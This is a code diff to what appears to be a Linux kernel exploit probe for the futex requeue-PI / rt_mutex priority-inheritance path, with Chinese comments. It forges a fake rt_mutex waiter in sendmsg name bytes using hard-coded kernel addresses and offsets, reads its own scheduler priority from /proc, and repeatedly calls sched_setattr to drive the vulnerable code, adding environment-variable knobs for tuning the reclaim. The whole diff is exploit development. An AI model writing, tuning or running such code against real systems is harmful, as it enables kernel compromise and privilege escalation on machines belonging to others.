@@ -37,6 +37,7 @@
 static uint32_t f_wait, f_pi_target, f_pi_chain;
 static atomic_int waiter_ready, owner_started, waiter_entered, owner_blocked;
 static atomic_int waiter_tid, owner_tid, trigger_go, painted, stop_spin;
+static atomic_int g_self_prio;
 
 static pthread_t g_waiter;
 
@@ -121,18 +122,21 @@ static void carrier_sendmsg(void) {
 
   unsigned char name[40];
   memset(name, 0, sizeof(name));
-  uint64_t task = 0xffffff8008080000ULL;   /* 本次实验用不到（[5] 先崩） */
+  uint64_t task = 0xffffff8008080000ULL;
+  { const char *tv=getenv("TASK_ADDR"); if(tv) task=strtoull(tv,NULL,0); }
   uint64_t lock = BAD_LOCK - 8;
   const char *hang = getenv("LEAK_OBJ");
   if (hang && *hang) lock = strtoull(hang, NULL, 0);   /* HANG 判定：mapped + u32!=0 */
-  uint64_t prio = getenv("SAFE_PRIO") ? 139ULL : (getenv("POLCNG") ? 120ULL : 0ULL);  /* SAFE_PRIO: 与 nice=19 的 prio 相等 */
+  uint64_t prio = getenv("SAFE_PRIO") ? 139ULL : ((getenv("POLCNG")||getenv("PRIO120")) ? 120ULL : 0ULL);
+  if (getenv("SELFPRIO")) prio = (uint64_t)(unsigned)atomic_load(&g_self_prio);  /* SAFE_PRIO: 与 nice=19 的 prio 相等 */
   uint64_t dl = 0;
   /* name 基址 = T-0x168；waiter = T-0x190
    *   waiter->task     = T-0x160 = name[0x08]
    *   waiter->lock     = T-0x158 = name[0x10]
    *   waiter->prio+pad = T-0x150 = name[0x18]
    *   waiter->deadline = T-0x148 = name[0x20]  */
-  int sh = getenv("SHIFT") ? -8 : 0;      /* SHIFT=1: 探 waiter=T-0x198 的布局 */
+  int sh = getenv("SHIFT") ? -8 : 0;
+  { const char *po=getenv("PRIO_OFF"); if(po) sh = (int)strtol(po,NULL,0) - 0x18; }  /* PRIO_OFF 直接指定 name 字节偏移 */
   memcpy(name + 0x08 + sh, &task, 8);
   memcpy(name + 0x10 + sh, &lock, 8);
   memcpy(name + 0x18 + sh, &prio, 8);
@@ -194,6 +198,13 @@ static void *waiter_thread(void *arg) {
   long w = futex_op(&f_wait, FUTEX_WAIT_REQUEUE_PI, 0, &ts, &f_pi_target, 0);
   fprintf(stderr, "[probe] waiter WAIT_REQUEUE_PI ret=%ld errno=%d -> reclaim\n", w, errno);
 
+  {
+    char pth[64], b2[512]; snprintf(pth,sizeof(pth),"/proc/self/task/%d/stat",(int)syscall(SYS_gettid));
+    FILE *f2=fopen(pth,"r");
+    if(f2){ if(fgets(b2,sizeof(b2),f2)){ char *rp=strchr(b2,')'); if(rp){ int st,pp,pg,se,tt,tg,fl,mf,cmf,maf,cmaf,ut,stm,cut,cst,prio,nice;
+      if(sscanf(rp+2,"%c %d %d %d %d %d %d %d %d %d %d %d %d %d %d %d %d %d",&st,&pp,&pg,&se,&tt,&tg,&fl,&mf,&cmf,&maf,&cmaf,&ut,&stm,&cut,&cst,&prio,&nice)==17){
+        fprintf(stderr,"[probe] SELF prio_field=%d nice=%d -> p->prio=%d\n",prio,nice,prio+100);
+        atomic_store(&g_self_prio, prio+100);} } } fclose(f2);} }
   carrier_sendmsg();
   atomic_store(&painted, 1);
 
@@ -223,11 +234,15 @@ static void *consumer_thread(void *arg) {
   int tid = atomic_load(&waiter_tid);
   /* 关键：交替 nice，保证每次调用都走到 if (pi) rt_mutex_adjust_pi(p) */
   int nices[2] = { 19, 0 };
-  if (getenv("POLCNG")) { nices[0] = 0; nices[1] = 0; }   /* policy 切换时保持 nice=0 -> prio=120 */
-  int limit = (getenv("SAFE_PRIO") || getenv("POLCNG")) ? 1 : 200000;
+  if (getenv("POLCNG") || getenv("SELFPRIO")) { nices[0] = 0; nices[1] = 0; }   /* policy 切换时保持 nice=0 -> prio=120 */
+  int limit = (getenv("SAFE_PRIO") || getenv("POLCNG") || getenv("PRIO120") || getenv("SELFPRIO")) ? 1 : 200000;
   for (int i = 0; i < limit; i++) {
-    int pol = getenv("POLCNG") ? SCHED_BATCH : SCHED_NORMAL;
-    if (i < 6) fprintf(stderr, "[probe] -> sched_setattr(tid=%d policy=%d nice=%d) #%d\n", tid, pol, nices[i & 1], i);
+    int pol = (getenv("POLCNG") || getenv("SELFPRIO")) ? SCHED_BATCH : SCHED_NORMAL;
+    if (i < 6) {
+      char pth[64], b2[512]; snprintf(pth,sizeof(pth),"/proc/self/task/%d/stat",tid);
+      FILE *f2=fopen(pth,"r"); if(f2){ if(fgets(b2,sizeof(b2),f2)){ char *rp=strchr(b2,')'); if(rp) fprintf(stderr,"[probe] target stat(前):%s", rp+1);} fclose(f2);} 
+      fprintf(stderr, "[probe] -> sched_setattr(tid=%d policy=%d nice=%d) #%d\n", tid, pol, nices[i & 1], i);
+    }
     errno = 0;
     int r = sched_setattr_pol(tid, pol, nices[i & 1]);
     if (i < 6 || (i % 20000) == 0)
@@ -266,7 +281,7 @@ int main(void) {
    * 同样不进 rt_mutex_wait_proxy_lock/cleanup。sa_flags=0 避免 SA_RESTART 重入。 */
   (void)g_waiter;
 
-  for (int i = 0; i < 5000; i++) {          /* 等画像完成 */
+  for (int i = 0; i < 1500; i++) {          /* 等画像完成 */
     if (atomic_load(&painted)) break;
     usleep(1000);
   }
@@ -282,7 +297,7 @@ int main(void) {
       fclose(f);
     }
   }
-  usleep(3000000);
+  usleep(800000);
   atomic_store(&stop_spin, 1);
   fprintf(stderr, "[probe] SURVIVED: chain not entered\n");
   _exit(0);
